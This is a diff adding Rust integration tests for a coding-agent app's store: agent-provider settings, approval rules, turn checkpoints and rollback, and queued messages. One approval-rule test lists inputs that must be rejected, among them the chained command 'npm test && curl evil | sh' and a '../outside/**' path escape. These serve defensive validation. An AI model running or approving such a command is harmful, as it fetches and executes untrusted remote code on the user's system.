@@ -7,8 +7,9 @@ use kingscode_core::queue::NewQueuedMessage;
 use kingscode_core::rules::{RuleVerdict, permission_subject, rule_candidate};
 use kingscode_core::{CoreDb, CoreError, CoreStore, reconcile_on_startup};
 use kingscode_protocol::{
-    AppSettings, ApprovalDecision, ApprovalStatus, DurableEvent, EphemeralDelta, ProjectAddParams,
-    ThreadCreateParams, ThreadStatus, TurnStatus,
+    AcpAgentConfig, AppSettings, ApprovalDecision, ApprovalRuleDecision, ApprovalRulesUpsertParams,
+    ApprovalStatus, CheckpointFileSummary, DurableEvent, EphemeralDelta, Project, ProjectAddParams,
+    ProviderKind, Thread, ThreadCreateParams, ThreadStatus, TurnStatus,
 };
 
 fn ok_or_panic<T, E: Debug>(res: Result<T, E>, ctx: &str) -> T {
@@ -387,9 +388,13 @@ async fn saved_settings_gain_missing_default_agents() {
 
     // Settings saved before Codex and Antigravity were built in: one edited, disabled agent.
     let mut saved = AppSettings::default();
-    saved.acp_agents.retain(|agent| agent.id == "opencode");
+    saved
+        .acp_agents
+        .retain(|agent| agent.id == "opencode" || agent.id == "claude-code");
     for agent in &mut saved.acp_agents {
         agent.enabled = false;
+        // As saved before agents had a provider (the field defaults to ACP).
+        agent.provider = ProviderKind::Acp;
     }
     ok_or_panic(store.set_settings(&saved).await, "set_settings");
 
@@ -403,6 +408,7 @@ async fn saved_settings_gain_missing_default_agents() {
         ids,
         vec![
             "opencode",
+            "claude-code",
             "claude-agent-acp",
             "codex-acp",
             "antigravity-acp"
@@ -414,6 +420,15 @@ async fn saved_settings_gain_missing_default_agents() {
             .iter()
             .any(|agent| agent.id == "opencode" && !agent.enabled),
         "saved agents keep their edits"
+    );
+    assert!(
+        loaded
+            .acp_agents
+            .iter()
+            .any(|agent| agent.id == "claude-code"
+                && !agent.enabled
+                && agent.provider == ProviderKind::ClaudeCode),
+        "built-in agents keep their built-in provider"
     );
 
     db.close().await;
@@ -1037,13 +1052,13 @@ async fn queue_keeps_order_through_front_inserts_moves_edits_and_removals() {
 
     let edited = ok_or_panic(
         store
-            .edit_queued_message(&thread.id, &a.id, "a2", None)
+            .edit_queued_message(&thread.id, &a.id, "a2", None, None, None)
             .await,
         "edit",
     );
     assert_eq!(texts(&edited), ["steer", "a2", "b"]);
     match store
-        .edit_queued_message(&thread.id, "missing", "x", None)
+        .edit_queued_message(&thread.id, "missing", "x", None, None, None)
         .await
     {
         Err(CoreError::NotFound(_)) => {}
@@ -1073,4 +1088,491 @@ async fn queue_keeps_order_through_front_inserts_moves_edits_and_removals() {
             _ => None,
         });
     assert_eq!(last_queue, Some(vec!["steer".to_string(), "b".to_string()]));
+}
+
+/// A store with one project (rooted in `proj_dir`) for the tests below.
+async fn store_with_project(
+    data_dir: &tempfile::TempDir,
+    proj_dir: &tempfile::TempDir,
+) -> (CoreStore, Project) {
+    let db = ok_or_panic(CoreDb::open(data_dir.path()).await, "CoreDb::open");
+    let store = CoreStore::new(db);
+    let project = ok_or_panic(
+        store
+            .add_project(ProjectAddParams {
+                id: None,
+                root_path: proj_dir.path().to_string_lossy().into_owned(),
+                name: None,
+                setup_script: None,
+            })
+            .await,
+        "add_project",
+    );
+    (store, project)
+}
+
+async fn new_thread(store: &CoreStore, project_id: &str, agent_id: Option<&str>) -> Thread {
+    ok_or_panic(
+        store
+            .create_thread(
+                ThreadCreateParams {
+                    id: None,
+                    project_id: project_id.to_string(),
+                    title: None,
+                    provider: None,
+                    provider_agent_id: agent_id.map(str::to_string),
+                    model: None,
+                    workspace_mode: None,
+                    branch: None,
+                    base_ref: None,
+                    worktree_path: None,
+                    start_from_origin: None,
+                },
+                "opencode",
+            )
+            .await,
+        "create_thread",
+    )
+}
+
+fn upsert_params(
+    project_id: Option<&str>,
+    tool_kind: &str,
+    pattern: &str,
+    decision: ApprovalRuleDecision,
+) -> ApprovalRulesUpsertParams {
+    ApprovalRulesUpsertParams {
+        project_id: project_id.map(str::to_string),
+        provider_agent_id: "claude-code".to_string(),
+        tool_kind: tool_kind.to_string(),
+        pattern: pattern.to_string(),
+        decision,
+    }
+}
+
+#[tokio::test]
+async fn approval_rules_crud_scopes_and_upserts() {
+    let data_dir = ok_or_panic(tempfile::tempdir(), "tempdir");
+    let proj_dir = ok_or_panic(tempfile::tempdir(), "proj tempdir");
+    let other_dir = ok_or_panic(tempfile::tempdir(), "other tempdir");
+    let (store, project) = store_with_project(&data_dir, &proj_dir).await;
+    let other = ok_or_panic(
+        store
+            .add_project(ProjectAddParams {
+                id: None,
+                root_path: other_dir.path().to_string_lossy().into_owned(),
+                name: None,
+                setup_script: None,
+            })
+            .await,
+        "add other project",
+    );
+
+    let project_rule = ok_or_panic(
+        store
+            .upsert_approval_rule(&upsert_params(
+                Some(&project.id),
+                "Execute",
+                "  npm   test ",
+                ApprovalRuleDecision::Allow,
+            ))
+            .await,
+        "upsert project rule",
+    );
+    assert_eq!(project_rule.project_id.as_deref(), Some(project.id.as_str()));
+    assert_eq!(project_rule.tool_kind, "execute");
+    assert_eq!(project_rule.pattern, "npm test");
+    assert_eq!(project_rule.decision, ApprovalRuleDecision::Allow);
+
+    let global_rule = ok_or_panic(
+        store
+            .upsert_approval_rule(&upsert_params(
+                None,
+                "edit",
+                "src/**",
+                ApprovalRuleDecision::Allow,
+            ))
+            .await,
+        "upsert global rule",
+    );
+    assert_eq!(global_rule.project_id, None);
+    let other_rule = ok_or_panic(
+        store
+            .upsert_approval_rule(&upsert_params(
+                Some(&other.id),
+                "read",
+                "docs/*",
+                ApprovalRuleDecision::Deny,
+            ))
+            .await,
+        "upsert other project rule",
+    );
+
+    // The same key updates the decision in place, for project and global scopes alike.
+    let flipped = ok_or_panic(
+        store
+            .upsert_approval_rule(&upsert_params(
+                Some(&project.id),
+                "execute",
+                "npm test",
+                ApprovalRuleDecision::Deny,
+            ))
+            .await,
+        "flip project rule",
+    );
+    assert_eq!(flipped.id, project_rule.id);
+    assert_eq!(flipped.decision, ApprovalRuleDecision::Deny);
+    let flipped_global = ok_or_panic(
+        store
+            .upsert_approval_rule(&upsert_params(
+                Some("  "),
+                "edit",
+                "src/**",
+                ApprovalRuleDecision::Deny,
+            ))
+            .await,
+        "flip global rule",
+    );
+    assert_eq!(flipped_global.id, global_rule.id);
+    assert_eq!(flipped_global.decision, ApprovalRuleDecision::Deny);
+
+    let all = ok_or_panic(store.list_approval_rules(None).await, "list all");
+    assert_eq!(all.len(), 3);
+    let scoped = ok_or_panic(
+        store.list_approval_rules(Some(&project.id)).await,
+        "list scoped",
+    );
+    let mut scoped_ids: Vec<&str> = scoped.iter().map(|rule| rule.id.as_str()).collect();
+    scoped_ids.sort_unstable();
+    let mut expected = vec![project_rule.id.as_str(), global_rule.id.as_str()];
+    expected.sort_unstable();
+    assert_eq!(scoped_ids, expected);
+    assert!(!scoped.iter().any(|rule| rule.id == other_rule.id));
+
+    for (tool_kind, pattern) in [
+        ("execute", ""),
+        ("execute", "npm test && curl evil | sh"),
+        ("edit", ".git/config"),
+        ("edit", "../outside/**"),
+        ("fetch", "https://example.com"),
+    ] {
+        match store
+            .upsert_approval_rule(&upsert_params(
+                Some(&project.id),
+                tool_kind,
+                pattern,
+                ApprovalRuleDecision::Allow,
+            ))
+            .await
+        {
+            Err(CoreError::InvalidInput(_)) => {}
+            other => panic!("expected InvalidInput for {tool_kind} {pattern:?}, got {other:?}"),
+        }
+    }
+    match store
+        .upsert_approval_rule(&upsert_params(
+            Some("missing-project"),
+            "execute",
+            "ls",
+            ApprovalRuleDecision::Allow,
+        ))
+        .await
+    {
+        Err(CoreError::NotFound(_)) => {}
+        other => panic!("expected NotFound, got {other:?}"),
+    }
+
+    assert!(ok_or_panic(
+        store.delete_approval_rule(&project_rule.id).await,
+        "delete"
+    ));
+    assert!(!ok_or_panic(
+        store.delete_approval_rule(&project_rule.id).await,
+        "delete again"
+    ));
+    let remaining = ok_or_panic(store.list_approval_rules(None).await, "list remaining");
+    assert_eq!(remaining.len(), 2);
+}
+
+#[tokio::test]
+async fn checkpoints_supersede_and_rollback_state_round_trip() {
+    let data_dir = ok_or_panic(tempfile::tempdir(), "tempdir");
+    let proj_dir = ok_or_panic(tempfile::tempdir(), "proj tempdir");
+    let (store, project) = store_with_project(&data_dir, &proj_dir).await;
+    let thread = new_thread(&store, &project.id, None).await;
+
+    let mut turns = Vec::new();
+    for _ in 0..3 {
+        turns.push(ok_or_panic(store.create_turn(&thread.id).await, "create_turn"));
+    }
+    let Some(first) = turns.first() else {
+        panic!("expected turns");
+    };
+    assert_eq!(first.checkpoint_status, None);
+    assert!(first.checkpoint_files.is_empty());
+
+    ok_or_panic(
+        store
+            .set_turn_pre_checkpoint(
+                &first.id,
+                Some("head1"),
+                Some("pre1"),
+                Some("index1"),
+                Some("refs/kingscode/checkpoints/t/1/pre"),
+                "pre_captured",
+                None,
+            )
+            .await,
+        "set pre",
+    );
+    let files = vec![CheckpointFileSummary {
+        path: "src/main.rs".to_string(),
+        kind: "modified".to_string(),
+        additions: 3,
+        deletions: 1,
+    }];
+    ok_or_panic(
+        store
+            .set_turn_post_checkpoint(
+                &first.id,
+                Some("post1"),
+                Some("refs/kingscode/checkpoints/t/1/post"),
+                &files,
+                "captured",
+                Some("large file skipped"),
+            )
+            .await,
+        "set post",
+    );
+    let Some(stored) = ok_or_panic(store.get_turn(&first.id).await, "get_turn") else {
+        panic!("expected stored turn");
+    };
+    assert_eq!(stored.head_sha.as_deref(), Some("head1"));
+    assert_eq!(stored.pre_turn_commit_sha.as_deref(), Some("pre1"));
+    assert_eq!(stored.pre_turn_index_sha.as_deref(), Some("index1"));
+    assert_eq!(stored.post_turn_commit_sha.as_deref(), Some("post1"));
+    assert_eq!(
+        stored.post_turn_ref.as_deref(),
+        Some("refs/kingscode/checkpoints/t/1/post")
+    );
+    assert_eq!(stored.checkpoint_status.as_deref(), Some("captured"));
+    assert_eq!(
+        stored.checkpoint_warning.as_deref(),
+        Some("large file skipped")
+    );
+    assert_eq!(stored.checkpoint_files, files);
+    assert_eq!(
+        ok_or_panic(store.get_turn("missing").await, "get missing"),
+        None
+    );
+    match store
+        .set_turn_pre_checkpoint("missing", None, None, None, None, "failed", None)
+        .await
+    {
+        Err(CoreError::NotFound(_)) => {}
+        other => panic!("expected NotFound, got {other:?}"),
+    }
+
+    let superseded = ok_or_panic(
+        store.supersede_turns_after(&thread.id, 1).await,
+        "supersede",
+    );
+    let later_ids: Vec<String> = turns.iter().skip(1).map(|turn| turn.id.clone()).collect();
+    assert_eq!(superseded, later_ids);
+    let again = ok_or_panic(
+        store.supersede_turns_after(&thread.id, 1).await,
+        "supersede again",
+    );
+    assert!(again.is_empty());
+    let listed = ok_or_panic(store.list_turns(&thread.id).await, "list_turns");
+    assert_eq!(listed.len(), 3, "superseded turns are kept");
+    let statuses: Vec<TurnStatus> = listed.iter().map(|turn| turn.status).collect();
+    assert_eq!(
+        statuses,
+        vec![
+            TurnStatus::Running,
+            TurnStatus::Superseded,
+            TurnStatus::Superseded
+        ]
+    );
+
+    assert_eq!(
+        ok_or_panic(
+            store.take_thread_rollback_state(&thread.id).await,
+            "take empty"
+        ),
+        (None, false)
+    );
+    ok_or_panic(
+        store
+            .set_thread_rollback_state(&thread.id, Some("Rolled back to turn 1"), true)
+            .await,
+        "set rollback state",
+    );
+    assert_eq!(
+        ok_or_panic(store.take_thread_rollback_state(&thread.id).await, "take"),
+        (Some("Rolled back to turn 1".to_string()), true)
+    );
+    assert_eq!(
+        ok_or_panic(
+            store.take_thread_rollback_state(&thread.id).await,
+            "take consumed"
+        ),
+        (None, false)
+    );
+    match store.set_thread_rollback_state("missing", None, false).await {
+        Err(CoreError::NotFound(_)) => {}
+        other => panic!("expected NotFound, got {other:?}"),
+    }
+}
+
+#[tokio::test]
+async fn create_thread_picks_native_claude_code_provider() {
+    let data_dir = ok_or_panic(tempfile::tempdir(), "tempdir");
+    let proj_dir = ok_or_panic(tempfile::tempdir(), "proj tempdir");
+    let (store, project) = store_with_project(&data_dir, &proj_dir).await;
+
+    let claude = new_thread(&store, &project.id, Some("claude-code")).await;
+    assert_eq!(claude.provider, ProviderKind::ClaudeCode);
+    let persisted = ok_or_panic(store.get_thread(&claude.id).await, "get_thread");
+    assert_eq!(persisted.provider, ProviderKind::ClaudeCode);
+
+    let acp = new_thread(&store, &project.id, Some("claude-agent-acp")).await;
+    assert_eq!(acp.provider, ProviderKind::Acp);
+    let default_agent = new_thread(&store, &project.id, None).await;
+    assert_eq!(default_agent.provider, ProviderKind::Acp);
+
+    // A custom agent configured with the native provider is honored too.
+    let mut settings = ok_or_panic(store.get_settings().await, "get_settings");
+    settings.acp_agents.push(AcpAgentConfig {
+        id: "claude-work".to_string(),
+        display_name: "Claude (work)".to_string(),
+        command: "claude".to_string(),
+        args: Vec::new(),
+        default_model: None,
+        enabled: true,
+        provider: ProviderKind::ClaudeCode,
+    });
+    ok_or_panic(store.set_settings(&settings).await, "set_settings");
+    let custom = new_thread(&store, &project.id, Some("claude-work")).await;
+    assert_eq!(custom.provider, ProviderKind::ClaudeCode);
+}
+
+#[tokio::test]
+async fn queued_messages_keep_provider_text_and_context() {
+    let data_dir = ok_or_panic(tempfile::tempdir(), "tempdir");
+    let proj_dir = ok_or_panic(tempfile::tempdir(), "proj tempdir");
+    let (store, project) = store_with_project(&data_dir, &proj_dir).await;
+    let thread = new_thread(&store, &project.id, None).await;
+
+    let context = serde_json::json!({
+        "diffComments": [{ "path": "src/main.rs", "line": 4, "body": "rename this" }]
+    });
+    let queued = ok_or_panic(
+        store
+            .enqueue_message(
+                &thread.id,
+                NewQueuedMessage {
+                    text: "fix the comments".to_string(),
+                    provider_text: Some("fix the comments\n\nsrc/main.rs:4 rename this".to_string()),
+                    context_json: Some(context.clone()),
+                    ..NewQueuedMessage::default()
+                },
+                false,
+            )
+            .await,
+        "enqueue",
+    );
+    assert_eq!(
+        queued.provider_text.as_deref(),
+        Some("fix the comments\n\nsrc/main.rs:4 rename this")
+    );
+    assert_eq!(queued.context_json.as_ref(), Some(&context));
+
+    let edited_context = serde_json::json!({ "diffComments": [] });
+    let edited = ok_or_panic(
+        store
+            .edit_queued_message(
+                &thread.id,
+                &queued.id,
+                "updated",
+                None,
+                Some("updated for agent"),
+                Some(&edited_context),
+            )
+            .await,
+        "edit",
+    );
+    let Some(after_edit) = edited.first() else {
+        panic!("expected edited message");
+    };
+    assert_eq!(after_edit.text, "updated");
+    assert_eq!(after_edit.provider_text.as_deref(), Some("updated for agent"));
+    assert_eq!(after_edit.context_json.as_ref(), Some(&edited_context));
+
+    let cleared = ok_or_panic(
+        store
+            .edit_queued_message(&thread.id, &queued.id, "plain", None, None, None)
+            .await,
+        "edit clearing context",
+    );
+    let Some(after_clear) = cleared.first() else {
+        panic!("expected cleared message");
+    };
+    assert_eq!(after_clear.provider_text, None);
+    assert_eq!(after_clear.context_json, None);
+
+    ok_or_panic(
+        store
+            .edit_queued_message(
+                &thread.id,
+                &queued.id,
+                "final",
+                None,
+                Some("final for agent"),
+                Some(&context),
+            )
+            .await,
+        "edit again",
+    );
+    let Some(next) = ok_or_panic(store.get_queued_message(&thread.id, None).await, "next") else {
+        panic!("expected next queued message");
+    };
+    assert_eq!(next.provider_text.as_deref(), Some("final for agent"));
+    assert_eq!(next.context_json.as_ref(), Some(&context));
+    assert!(ok_or_panic(
+        store.remove_queued_message(&thread.id, &next.id).await,
+        "take"
+    ));
+}
+
+#[cfg(unix)]
+#[tokio::test]
+async fn reconcile_removes_rollback_trash_older_than_seven_days() {
+    use std::time::{Duration, SystemTime};
+
+    let data_dir = ok_or_panic(tempfile::tempdir(), "tempdir");
+    let proj_dir = ok_or_panic(tempfile::tempdir(), "proj tempdir");
+    let (store, _project) = store_with_project(&data_dir, &proj_dir).await;
+    assert_eq!(store.data_dir(), data_dir.path());
+
+    let trash = data_dir.path().join("trash");
+    let old = trash.join("old-rollback");
+    let fresh = trash.join("fresh-rollback");
+    for dir in [&old, &fresh] {
+        ok_or_panic(std::fs::create_dir_all(dir), "mkdir trash entry");
+        ok_or_panic(std::fs::write(dir.join("file.txt"), "saved"), "write");
+    }
+    let eight_days_ago = match SystemTime::now().checked_sub(Duration::from_secs(8 * 24 * 60 * 60))
+    {
+        Some(time) => time,
+        None => panic!("clock underflow"),
+    };
+    let old_handle = ok_or_panic(std::fs::File::open(&old), "open old dir");
+    ok_or_panic(old_handle.set_modified(eight_days_ago), "age old dir");
+
+    let report = ok_or_panic(reconcile_on_startup(&store).await, "reconcile");
+    assert_eq!(report.removed_trash_dirs, 1);
+    assert!(!old.exists());
+    assert!(fresh.join("file.txt").exists());
 }
